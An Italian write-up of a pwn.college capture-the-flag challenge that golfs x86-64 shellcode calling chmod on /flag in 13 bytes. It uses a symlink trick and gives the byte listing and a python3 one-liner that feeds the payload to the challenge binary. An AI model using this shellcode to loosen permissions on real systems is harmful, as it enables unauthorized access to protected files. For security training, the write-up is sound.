@@ -1,0 +1,64 @@
+---[ SHELLC0DE PiLL log.001 
+
+section .CONTESTO
+
+;pwn.college è una piattaforma di addestramento cybersecurity sviluppata da Arizona State University, pensata per portare lo studente dal "non so da dove iniziare" fino al pwn di kernel e browser. La serie "byte-budget" è una delle più insidiose: ti dà uno shellcode da iniettare in un binario, ma ti impone un tetto di byte rigidissimo. Non basta che lo shellcode funzioni: deve essere compatto. È il regno dello shellcode golfing, dove ogni byte conta e ogni istruzione va giustificata.
+
+;il challenge di oggi: chmod("/flag", 4) in massimo 18 byte.
+
+;costruire la stringa "/flag\0" sullo stack sembra la via naturale
+
+push 0x67616c66   ; 5 byte — "flag"
+push 0x2f         ; 2 byte — "/"
+push 0            ; 2 byte — null terminator
+;... tot 9 byte solo per la stringa
+
+;restano 9 byte per syscall, registri e ret. Si può fare, ma è stretto e fragile: basta un byte di troppo e il segfault ti mangia l'ambiente Docker.
+
+_Errore_Comune:
+
+;infilarsi nel tunnel di ottimizzare push/pop, usare `inc byte [rsp+3]`, sfruttare il little-endian... sono tutte tecniche legittime, ma ti fanno perdere di vista il punto: il challenge non ti chiede di costruire "/flag". Ti chiede di fare chmod su /flag. Sono due cose diverse.
+
+_Il_Trucco:
+
+;se la stringa è troppo lunga, non costruirla. Usa un symlink.
+
+$ ln -s /flag a
+
+chmod() segue i symlink di default: fare chmod("a", 4) equivale a fare
+chmod("/flag", 4). E "a\0" sullo stack ci entra con un solo push.
+
+;il numero di syscall chmod su x86-64 è 90 (0x5a)..
+
+section .SHELLCODE 
+
+6a 61         push 0x61        ; 'a'
+48 89 e7      mov rdi, rsp     ; rdi = &"a"
+40 b6 04      mov sil, 4       ; mode = S_IROTH
+b0 5a         mov al, 0x5a     ; sys_chmod
+0f 05         syscall
+c3            ret
+
+;13 byte
+
+;mov sil, 4 setta solo il byte basso di rsi — i bit alti restano quello che c'era prima (qui zero, perché l'execve di un ELF statico
+azzera i registri general-purpose tranne rsp). fuori da questo contesto controllato l'assunzione può saltare: è il tipo di bug che fa fallire lo shellcode golfing "in the wild".
+
+_Test:
+
+python3 -c 'import sys; sys.stdout.buffer.write(b"\x6a\x61\x48\x89\xe7\x40\xb6\x04\xb0\x5a\x0f\x05\xc3")' | /challenge/byte-budget
+
+section .CONCLUSIONE
+
+;lo shellcode golfing non è una gara di chi scrive l'assembly più corto. È un esercizio di pensiero laterale. Quando un vincolo sembra stringerti da tutte le parti, la domanda giusta non è "come ottimizzo questa sequenza?" ma "posso evitare del tutto di doverla scrivere?".
+
+;in questo challenge, la risposta era: sì, se smetti di costruire "/flag" e inizi a pensare a cosa chmod fa davvero. 
+
+È lo stesso mindset del reverse engineering: non guardare il codice, guarda cosa il codice *fa*. E poi chiediti se puoi fargli fare la stessa cosa in un modo che l'autore non aveva previsto.
+
+13 byte su 18 disponibili. Margine: 5 byte.
+
+section .RIFERIMENTI
+
+- pwn.college — Software Security, byte-budget series
+- man 2 chmod
